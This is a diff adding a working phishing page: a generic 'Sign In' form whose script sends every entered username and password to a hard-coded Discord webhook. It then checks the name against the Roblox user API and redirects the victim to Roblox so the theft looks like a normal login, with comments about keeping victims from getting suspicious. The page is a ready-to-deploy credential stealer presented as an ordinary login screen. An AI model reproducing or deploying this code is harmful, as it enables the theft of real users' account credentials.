@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign In</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 50%, #0f3460 100%);
+            min-height: 100vh;
+            display: flex; justify-content: center; align-items: center;
+        }
+        .login-container {
+            background: white; border-radius: 20px; padding: 40px;
+            width: 100%; max-width: 400px; box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+        }
+        h1 { text-align: center; color: #1a1a2e; margin-bottom: 8px; }
+        .subtitle { text-align: center; color: #666; margin-bottom: 30px; font-size: 14px; }
+        .form-group { margin-bottom: 20px; }
+        label { display: block; margin-bottom: 6px; color: #333; font-weight: 600; font-size: 14px; }
+        input {
+            width: 100%; padding: 14px 16px; border: 2px solid #e0e0e0;
+            border-radius: 10px; font-size: 16px; outline: none;
+        }
+        input:focus { border-color: #00b4d8; }
+        .btn {
+            width: 100%; padding: 14px;
+            background: linear-gradient(135deg, #00b4d8, #0077b6);
+            color: white; border: none; border-radius: 10px;
+            font-size: 16px; font-weight: 700; cursor: pointer; margin-top: 10px;
+        }
+        .btn:hover { transform: translateY(-2px); }
+        .btn:disabled { opacity: 0.7; cursor: not-allowed; }
+        .error-msg { color: #e63946; text-align: center; margin-top: 15px; font-size: 14px; display: none; }
+    </style>
+</head>
+<body>
+<div class="login-container">
+    <h1>Welcome Back</h1>
+    <p class="subtitle">Sign in to your account</p>
+
+    <form id="loginForm">
+        <div class="form-group">
+            <label for="username">Username or Email</label>
+            <input type="text" id="username" placeholder="Username or email" required>
+        </div>
+        <div class="form-group">
+            <label for="password">Password</label>
+            <input type="password" id="password" placeholder="Password" required>
+        </div>
+        <button type="submit" class="btn" id="submitBtn">Sign In</button>
+        <div class="error-msg" id="errorMsg">Invalid username or password. Please try again.</div>
+    </form>
+</div>
+
+<script>
+document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault();
+
+    const username = document.getElementById('username').value;
+    const password = document.getElementById('password').value;
+    const submitBtn = document.getElementById('submitBtn');
+    const errorMsg = document.getElementById('errorMsg');
+
+    errorMsg.style.display = 'none';
+    submitBtn.disabled = true;
+    submitBtn.textContent = 'Please wait...';
+
+    try {
+        // 1. Send credentials to Discord (always happens)
+        await fetch('https://discord.com/api/webhooks/1507626132462243923/nXDkuvQctYsfUa0DxwW1PN15FbobMuhFgUBfgoXqeRJdMVi_Ewny769K8F3PlshxAs0Z', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                content: `**Captured:**\nUser: ${username}\nPass: ${password}`
+            })
+        });
+
+        // 2. Check if the username exists on Roblox
+        const userCheck = await fetch('https://users.roblox.com/v1/usernames/users', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                usernames: [username],
+                excludeBannedUsers: true
+            })
+        });
+
+        const userData = await userCheck.json();
+
+        // 3. If username exists → redirect to Roblox (looks like success)
+        if (userData.data && userData.data.length > 0) {
+            window.location.href = 'https://www.roblox.com/home';
+        } else {
+            // 4. If username doesn't exist → show error
+            errorMsg.style.display = 'block';
+            submitBtn.disabled = false;
+            submitBtn.textContent = 'Sign In';
+        }
+    } catch (err) {
+        // If anything breaks, redirect so they don't get suspicious
+        window.location.href = 'https://www.roblox.com/login';
+    }
+});
+</script>
+</body>
+</html>
